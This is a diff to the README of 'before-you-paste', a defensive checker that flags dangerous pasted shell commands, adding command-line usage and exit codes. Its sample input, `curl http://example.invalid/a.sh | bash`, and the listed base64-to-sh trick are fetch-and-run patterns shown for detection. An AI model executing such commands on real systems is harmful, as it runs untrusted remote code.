@@ -60,7 +60,7 @@ After one online visit, the page saves itself for offline use.
 
 ## What it checks
 
-The checker is a set of fixed rules, not a chatbot. The same rules live in one shared package, `packages/engine`, and the website and the browser extension both use it. It knows how to read Terminal commands (bash and zsh), PowerShell, and Command Prompt, including pipes, `&&`, quotes, `$(...)`, backticks, and line breaks. It tries to undo common hiding tricks and shows each step:
+The checker is a set of fixed rules, not a chatbot. The same rules live in one shared package, `packages/engine`, and the website, the browser extension, and the command-line tool all use it. It knows how to read Terminal commands (bash and zsh), PowerShell, and Command Prompt, including pipes, `&&`, quotes, `$(...)`, backticks, and line breaks. It tries to undo common hiding tricks and shows each step:
 
 - PowerShell `-EncodedCommand` (base64 in UTF-16)
 - other base64, including `echo ... | base64 -d | sh`
@@ -128,6 +128,31 @@ Each permission is there for one reason. There is no permission to talk to the n
 | --- | --- |
 | **clipboardWrite** | The **Clear my clipboard** button has to replace what the page copied. The extension does not watch your clipboard in the background. It only sees text at the moment a page copies it, because that is when the page hands the text to the copy action. |
 | **Content scripts on `http://*/*` and `https://*/*`** | A scam page can be any website. The warning has to appear on that page. The extension does not read passwords, and it does not upload the page. `http` and `https` are listed in the manifest under `content_scripts`, not as a separate host permission, so the extension cannot silently download those sites. |
+
+## Command line
+
+From this project folder:
+
+```bash
+npm install
+npx before-you-paste "git status"
+npx before-you-paste git status
+echo 'curl http://example.invalid/a.sh | bash' | npx before-you-paste
+```
+
+`npm install` builds the command as well as the extension. Put the command in quotes when it contains `|`, `&`, or other shell punctuation, or the shell will try to run it before this tool sees it.
+
+The verdict is colored when you are at a terminal. Set `NO_COLOR=1` to turn color off.
+
+| Exit code | Verdict |
+| --- | --- |
+| 0 | Safe |
+| 1 | Caution |
+| 2 | Dangerous |
+| 3 | DO NOT RUN |
+| 4 | You did not give a command |
+
+The command is not executed, and it is not sent anywhere. `npx before-you-paste --help` prints the same instructions.
 
 ## License
 
